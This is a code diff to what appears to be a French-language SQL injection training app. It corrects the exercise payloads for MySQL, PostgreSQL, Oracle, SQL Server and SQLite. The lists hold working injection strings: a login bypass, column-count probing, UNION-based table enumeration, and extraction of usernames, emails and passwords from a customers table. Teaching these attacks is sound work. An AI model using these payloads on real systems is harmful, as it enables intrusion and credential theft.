@@ -41,7 +41,7 @@ export const exercises: Exercise[] = [
         sgbd: 'MySQL 8 (par défaut)',
         commands: [
           "login admin x' OR '1'='1' -- ",
-          "dump x order by 4' -- ",
+          "dump x' order by 4 -- ",
           "dump x' union select null, null, null -- ",
           "dump x' union select null, table_name, null from information_schema.tables where table_schema=database() -- ",
           "dump x' union select username, email, password from customers -- ",
@@ -53,7 +53,7 @@ export const exercises: Exercise[] = [
         commands: [
           'db postgres',
           "login admin x' OR '1'='1' -- ",
-          "dump x order by 4' -- ",
+          "dump x' order by 4 -- ",
           "dump x' union select null, null, null -- ",
           "dump x' union select null, table_name, null from information_schema.tables where table_schema='public' -- ",
           "dump x' union select username, email, password from customers -- ",
@@ -65,8 +65,8 @@ export const exercises: Exercise[] = [
         commands: [
           'db oracle',
           "login admin x' OR '1'='1' -- ",
-          "dump x order by 4' -- ",
-          "dump x' union select null, null, null -- ",
+          "dump x' order by 4 -- ",
+          "dump x' union select null, null, null from dual -- ",
           "dump x' union select null, table_name, null from all_tables where rownum <= 5 -- ",
           "dump x' union select username, email, password from customers -- ",
         ],
@@ -77,7 +77,7 @@ export const exercises: Exercise[] = [
         commands: [
           'db mssql',
           "login admin x' OR '1'='1' -- ",
-          "dump x order by 4' -- ",
+          "dump x' order by 4 -- ",
           "dump x' union select null, null, null -- ",
           "dump x' union select null, name, null from sys.tables -- ",
           "dump x' union select username, email, password from customers -- ",
@@ -89,7 +89,7 @@ export const exercises: Exercise[] = [
         commands: [
           'db sqlite',
           "login admin x' OR '1'='1' -- ",
-          "dump x order by 4' -- ",
+          "dump x' order by 4 -- ",
           "dump x' union select null, null, null -- ",
           "dump x' union select null, name, null from sqlite_master where type='table' -- ",
           "dump x' union select username, email, password from customers -- ",
